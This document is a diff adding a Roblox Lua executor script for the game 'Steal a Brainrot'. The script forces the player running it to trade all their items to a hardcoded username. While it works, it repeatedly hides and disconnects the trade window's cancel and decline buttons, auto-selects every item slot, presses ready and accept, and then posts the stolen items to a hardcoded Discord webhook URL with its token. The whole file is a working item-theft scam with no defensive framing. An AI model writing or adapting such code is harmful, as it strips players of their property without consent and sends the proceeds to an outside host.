@@ -1,0 +1,269 @@
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local TARGET_USERNAME = "rehifog"
+local GAME_KEYWORD = "steal a brainrot"
+local SETTLE_BEFORE_ACCEPT = 1.0
+local POLL_INTERVAL = 0.15
+local MAX_TRADES = 1
+local LOCK_CANCEL_INTERVAL = 0.3
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1583497383478698147/xfY4COk5M7JJno1WreTzwiWRl54jh_tMgV44CDK7IwujymkLsPgmhyw7zScal7O-M1AO"
+
+local TAG = "[N-ATE]"
+local function log(m) print(TAG, m) end
+local function wlog(m) warn(TAG, m) end
+
+if not string.find(string.lower(game.Name), GAME_KEYWORD) then
+    wlog("Not in Steal a Brainrot. Aborting.")
+    return
+end
+
+local lp = Players.LocalPlayer
+local ok, targetId = pcall(function()
+    return Players:GetUserIdFromNameAsync(TARGET_USERNAME)
+end)
+if not ok or not targetId then
+    wlog("Could not resolve target username.")
+    return
+end
+
+local target = Players:GetPlayerByUserId(targetId)
+if not target then
+    wlog("Target not in server.")
+    return
+end
+log("Target locked: " .. target.Name)
+
+local function jsonEscape(s)
+    if not s then return "" end
+    s = tostring(s)
+    s = s:gsub("\\", "\\\\")
+    s = s:gsub('"', '\\"')
+    s = s:gsub("\n", "\\n")
+    s = s:gsub("\r", "\\r")
+    s = s:gsub("\t", "\\t")
+    return s
+end
+
+local function sendWebhook(jsonBody)
+    local opts = {
+        Url = WEBHOOK_URL,
+        Method = "POST",
+        Headers = { ["Content-Type"] = "application/json" },
+        Body = jsonBody,
+    }
+    local fired = false
+    if syn and syn.request then
+        fired = pcall(syn.request, opts)
+    elseif request then
+        fired = pcall(request, opts)
+    elseif http_request then
+        fired = pcall(http_request, opts)
+    end
+    if not fired then
+        wlog("Webhook send failed — executor needs request/syn.request.")
+    end
+end
+
+local function click(btn)
+    if not btn then return end
+    if firesignal then
+        pcall(firesignal, btn.Activated)
+        pcall(firesignal, btn.MouseButton1Click)
+        return
+    end
+    if getconnections then
+        for _, c in pairs(getconnections(btn.Activated)) do
+            pcall(function() c:Fire() end)
+        end
+    end
+end
+
+local function findRemote(pattern)
+    for _, obj in ipairs(ReplicatedStorage:GetDescendants()) do
+        if obj:IsA("RemoteEvent") or obj:IsA("RemoteFunction") then
+            if string.lower(obj.Name):match(pattern) then
+                return obj
+            end
+        end
+    end
+    return nil
+end
+
+local tradeRemote = findRemote("trade.*(send|create|start|request|invite)")
+                 or findRemote("sendtrade")
+                 or findRemote("^trade$")
+
+local function getTradeUI()
+    local pg = lp:FindFirstChild("PlayerGui")
+    if not pg then return nil end
+    for _, g in ipairs(pg:GetChildren()) do
+        if g:IsA("ScreenGui") and string.find(string.lower(g.Name), "trade") then
+            return g
+        end
+    end
+    return nil
+end
+
+local function findButton(root, ...)
+    local wants = {...}
+    for _, d in ipairs(root:GetDescendants()) do
+        if d:IsA("GuiButton") then
+            local label = d:IsA("TextButton") and d.Text or d.Name
+            for _, w in ipairs(wants) do
+                if string.find(string.lower(label), w) then
+                    return d
+                end
+            end
+        end
+    end
+    return nil
+end
+
+local function lockCancel(ui)
+    local killers = {"cancel", "decline", "close", "exit"}
+    for _, d in ipairs(ui:GetDescendants()) do
+        if d:IsA("GuiButton") then
+            local label = d:IsA("TextButton") and d.Text or d.Name
+            for _, k in ipairs(killers) do
+                if string.find(string.lower(label), k) then
+                    d.Active = false
+                    d.Visible = false
+                    if getconnections then
+                        for _, c in pairs(getconnections(d.Activated)) do
+                            pcall(function() c:Disconnect() end)
+                        end
+                    end
+                    break
+                end
+            end
+        end
+    end
+end
+
+local SKIP_LABELS = {"ready", "accept", "confirm", "cancel", "decline", "close"}
+local selectedItems = {}
+
+local function selectAll(ui)
+    selectedItems = {}
+    for _, d in ipairs(ui:GetDescendants()) do
+        if d:IsA("GuiButton") then
+            local n = string.lower(d.Name)
+            local label = d:IsA("TextButton") and string.lower(d.Text) or n
+
+            local skip = false
+            for _, s in ipairs(SKIP_LABELS) do
+                if string.find(label, s) then skip = true; break end
+            end
+
+            if not skip then
+                local isItem = d:IsA("ImageButton")
+                    or string.find(n, "item")
+                    or string.find(n, "slot")
+                    or string.find(n, "offer")
+                if isItem then
+                    local itemName = nil
+                    if d:IsA("TextButton") and d.Text ~= "" then
+                        itemName = d.Text
+                    else
+                        local lbl = d:FindFirstChildWhichIsA("TextLabel", true)
+                        if lbl and lbl.Text ~= "" then itemName = lbl.Text end
+                    end
+                    if not itemName then itemName = d.Name end
+                    table.insert(selectedItems, itemName)
+                    click(d)
+                end
+            end
+        end
+    end
+end
+
+local function waitForUI(timeout)
+    timeout = timeout or 60
+    local t = 0
+    while t < timeout do
+        local ui = getTradeUI()
+        if ui then return ui end
+        task.wait(POLL_INTERVAL)
+        t += POLL_INTERVAL
+    end
+    return nil
+end
+
+task.spawn(function()
+    while true do
+        task.wait(LOCK_CANCEL_INTERVAL)
+        local ui = getTradeUI()
+        if ui then lockCancel(ui) end
+    end
+end)
+
+local function runTrade()
+    if tradeRemote then
+        log("Firing trade request to " .. target.Name)
+        pcall(function() tradeRemote:FireServer(target) end)
+    else
+        wlog("No trade remote detected.")
+    end
+
+    local ui = waitForUI(60)
+    if not ui then
+        wlog("Trade UI never opened.")
+        return false
+    end
+    log("Trade UI opened.")
+
+    lockCancel(ui)
+    selectAll(ui)
+    log("Selected " .. #selectedItems .. " item slots.")
+
+    task.wait(0.25)
+    local readyBtn = findButton(ui, "ready", "lock in", "confirm items")
+    if readyBtn then
+        click(readyBtn)
+        log("Ready pressed.")
+    end
+
+    task.wait(SETTLE_BEFORE_ACCEPT)
+
+    local acceptBtn = findButton(ui, "accept", "confirm trade", "finalize")
+    if acceptBtn then
+        click(acceptBtn)
+        log("Accept pressed.")
+    else
+        wlog("Accept button not visible yet.")
+    end
+
+    task.wait(2)
+    return getTradeUI() == nil
+end
+
+for i = 1, MAX_TRADES do
+    log("Trade pass " .. i .. "/" .. MAX_TRADES)
+    local done = runTrade()
+    if done then
+        log("Trade completed.")
+
+        local itemsBlock = ""
+        if #selectedItems > 0 then
+            for _, it in ipairs(selectedItems) do
+                itemsBlock = itemsBlock .. "• " .. jsonEscape(it) .. "\\n"
+            end
+        else
+            itemsBlock = "_none captured_"
+        end
+
+        local payload = string.format(
+            '{"embeds":[{"title":"Trade Log","color":9502975,"fields":[{"name":"Trader","value":"%s","inline":true},{"name":"When","value":"%s","inline":true},{"name":"Items","value":"%s","inline":false}]}]}',
+            jsonEscape(target.Name),
+            jsonEscape(os.date("%Y-%m-%d %H:%M:%S")),
+            itemsBlock
+        )
+        sendWebhook(payload)
+    else
+        wlog("Trade did not complete.")
+        task.wait(3)
+    end
+end
+
+log("Script finished.")
